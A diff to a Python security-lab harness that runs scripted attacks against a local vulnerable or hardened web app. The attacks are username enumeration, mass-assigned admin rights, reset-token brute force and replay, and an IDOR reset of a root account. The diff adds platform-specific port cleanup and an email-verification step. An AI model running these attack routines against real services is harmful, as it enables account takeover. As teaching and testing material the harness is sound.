@@ -37,11 +37,19 @@ _proc = {"p": None, "target": "vulnerable"}
 # Target subprocess management
 # --------------------------------------------------------------------------
 def _kill_port_5000():
-    subprocess.run(
-        ["powershell", "-NoProfile", "-Command",
-         "Get-NetTCPConnection -LocalPort 5000 -State Listen -ErrorAction SilentlyContinue | "
-         "ForEach-Object { Stop-Process -Id $_.OwningProcess -Force -ErrorAction SilentlyContinue }"],
-        capture_output=True)
+    """Free :5000 from a target left over by an earlier run. Windows uses
+    PowerShell; macOS/Linux use lsof. Missing tools are ignored, because the
+    readiness probe in start_target() catches a port that is still busy."""
+    if os.name == "nt":
+        cmd = ["powershell", "-NoProfile", "-Command",
+               "Get-NetTCPConnection -LocalPort 5000 -State Listen -ErrorAction SilentlyContinue | "
+               "ForEach-Object { Stop-Process -Id $_.OwningProcess -Force -ErrorAction SilentlyContinue }"]
+    else:
+        cmd = ["sh", "-c", "lsof -ti tcp:5000 -sTCP:LISTEN | xargs -r kill"]
+    try:
+        subprocess.run(cmd, capture_output=True)
+    except FileNotFoundError:
+        pass
 
 
 def start_target(target):
@@ -103,6 +111,18 @@ def call(method, path, json=None, headers=None, label="", note=""):
     }
 
 
+def _complete_verification(email):
+    """Hardened build: accounts go live only after email verification. The
+    attacker follows the link in their OWN inbox (the lab runs the hardened
+    target with HARNESS_EXPOSE_TOKENS=1). No-op against the vulnerable build."""
+    try:
+        mail = requests.get(f"{TARGET_BASE}/outbox", timeout=5).json().get(email) or {}
+    except Exception:
+        return
+    if mail.get("kind") == "verify" and mail.get("token"):
+        requests.post(f"{TARGET_BASE}/verify-email", json={"token": mail["token"]}, timeout=5)
+
+
 def reset_state():
     """Fresh target state (in-memory apps reset on restart)."""
     start_target(_proc["target"])
@@ -119,7 +139,7 @@ def a1_enroll_enum():
     found = []
     for name, kind in probes:
         s = call("POST", "/register",
-                 json={"username": name, "email": f"probe_{name}@nope.invalid", "password": "x"},
+                 json={"username": name, "email": f"probe_{name}@nope.invalid", "password": "probe-password-long"},
                  label=f"Register username '{name}' ({kind})",
                  note="Distinct error reveals existence" )
         steps.append(s)
@@ -134,21 +154,24 @@ def a1_enroll_enum():
 
 def a2_mass_assign():
     honest = call("POST", "/register",
-                  json={"username": "honest_user", "email": "honest@demo.example", "password": "pw1"},
+                  json={"username": "honest_user", "email": "honest@demo.example", "password": "honest-password-123"},
                   label="Honest signup (no privilege field)")
     evil = call("POST", "/register",
-                json={"username": "mallory", "email": "mallory@evil.example", "password": "pw2", "is_admin": 1},
+                json={"username": "mallory", "email": "mallory@evil.example", "password": "mallory-password-456", "is_admin": 1},
                 label="Malicious signup WITH is_admin:1",
                 note="The whole attack is this one extra key")
-    lh = call("POST", "/login", json={"email": "honest@demo.example", "password": "pw1"},
+    _complete_verification("honest@demo.example")
+    _complete_verification("mallory@evil.example")
+    lh = call("POST", "/login", json={"email": "honest@demo.example", "password": "honest-password-123"},
               label="Login as honest_user")
-    lm = call("POST", "/login", json={"email": "mallory@evil.example", "password": "pw2"},
+    lm = call("POST", "/login", json={"email": "mallory@evil.example", "password": "mallory-password-456"},
               label="Login as mallory -> read server-assigned privilege")
-    gain = isinstance(lm["response"], dict) and lm["response"].get("is_admin") is True
-    return {"steps": [honest, evil, lh, lm],
-            "verdict": {"gain": gain,
-                        "label": ("PRIVILEGE ESCALATION: mallory is admin" if gain
-                                  else "BLOCKED: is_admin ignored, mallory is a normal user")}}
+    resp = lm["response"] if isinstance(lm["response"], dict) else {}
+    gain = resp.get("is_admin") is True
+    label = ("PRIVILEGE ESCALATION: mallory is admin" if gain
+             else "BLOCKED: is_admin ignored, mallory is a normal user" if resp.get("is_admin") is False
+             else "INCONCLUSIVE: mallory could not log in, privilege never checked")
+    return {"steps": [honest, evil, lh, lm], "verdict": {"gain": gain, "label": label}}
 
 
 def a3_recovery_enum():
@@ -203,21 +226,21 @@ def a5_weak_secrets():
     for cand in range(lo, hi + 1):
         tries += 1
         r = requests.post(f"{TARGET_BASE}/reset-password",
-                          json={"token": str(cand), "new_password": "predicted_pwn", "email": VICTIM},
+                          json={"token": str(cand), "new_password": "predicted_token_pwn", "email": VICTIM},
                           timeout=5)
         if r.status_code == 200:
             found = str(cand)
             break
     scan = {"label": f"Brute-force the {hi-lo+1}-value time window (no mailbox access)",
             "method": "POST", "url": f"{TARGET_BASE}/reset-password x{tries}",
-            "headers": None, "body": {"token": "<epoch-ms candidates>", "new_password": "predicted_pwn"},
+            "headers": None, "body": {"token": "<epoch-ms candidates>", "new_password": "predicted_token_pwn"},
             "status": 200 if found else 400,
             "response": (f"HIT: token={found} after {tries} guesses" if found
                          else f"no hit in {tries} guesses"),
             "note": "token space is only a few hundred integers" if found else "token is high-entropy"}
     steps = [trig, scan]
     if found:
-        lr = call("POST", "/login", json={"email": VICTIM, "password": "predicted_pwn"},
+        lr = call("POST", "/login", json={"email": VICTIM, "password": "predicted_token_pwn"},
                   label="Login as victim with predicted-token password")
         steps.append(lr)
         gain = isinstance(lr["response"], dict) and lr["response"].get("status") == "ok"
@@ -243,11 +266,11 @@ def a6_replay():
         token = box["response"][VICTIM]["token"]
     except Exception:
         token = None
-    u1 = call("POST", "/reset-password", json={"token": token, "new_password": "replay_A", "email": VICTIM},
+    u1 = call("POST", "/reset-password", json={"token": token, "new_password": "replay_password_A", "email": VICTIM},
               label="Use the token (attempt #1)")
-    u2 = call("POST", "/reset-password", json={"token": token, "new_password": "replay_B", "email": VICTIM},
+    u2 = call("POST", "/reset-password", json={"token": token, "new_password": "replay_password_B", "email": VICTIM},
               label="REPLAY the SAME token (attempt #2)", note="Should a used token still work?")
-    l2 = call("POST", "/login", json={"email": VICTIM, "password": "replay_B"},
+    l2 = call("POST", "/login", json={"email": VICTIM, "password": "replay_password_B"},
               label="Login with the replayed password")
     gain = isinstance(l2["response"], dict) and l2["response"].get("status") == "ok"
     return {"steps": [box, u1, u2, l2],
@@ -280,12 +303,13 @@ def a7_otp_bruteforce():
 
 
 def a8_idor():
-    base = call("POST", "/login", json={"email": "root@corp.example", "password": "pwned_by_idor"},
+    base = call("POST", "/login", json={"email": "root@corp.example", "password": "pwned_by_idor_123"},
                 label="Baseline: can attacker log into root? (expect 401)")
-    call("POST", "/register", json={"username": "atk", "email": "atk@evil.example", "password": "atk"})
+    call("POST", "/register", json={"username": "atk", "email": "atk@evil.example", "password": "attacker-own-password"})
+    _complete_verification("atk@evil.example")
     reg = {"label": "Attacker registers their OWN normal account",
            "method": "POST", "url": f"{TARGET_BASE}/register", "headers": None,
-           "body": {"username": "atk", "email": "atk@evil.example", "password": "atk"},
+           "body": {"username": "atk", "email": "atk@evil.example", "password": "attacker-own-password"},
            "status": 200, "response": "registered", "note": ""}
     call("POST", "/forgot-password", json={"email": "atk@evil.example"})
     box = requests.get(f"{TARGET_BASE}/outbox", timeout=5).json()
@@ -295,10 +319,10 @@ def a8_idor():
                 "status": 200, "response": {"atk_token": (token[:16]+"..." if token else None)},
                 "note": "a token they are fully entitled to"}
     attack = call("POST", "/reset-password",
-                  json={"token": token, "new_password": "pwned_by_idor", "email": "root@corp.example"},
+                  json={"token": token, "new_password": "pwned_by_idor_123", "email": "root@corp.example"},
                   label="Reset with attacker's token but email=root@corp.example",
                   note="Which account does the server change?")
-    after = call("POST", "/login", json={"email": "root@corp.example", "password": "pwned_by_idor"},
+    after = call("POST", "/login", json={"email": "root@corp.example", "password": "pwned_by_idor_123"},
                  label="Login to ROOT with attacker's chosen password")
     gain = isinstance(after["response"], dict) and after["response"].get("is_admin") is True
     return {"steps": [base, reg, tok_step, attack, after],
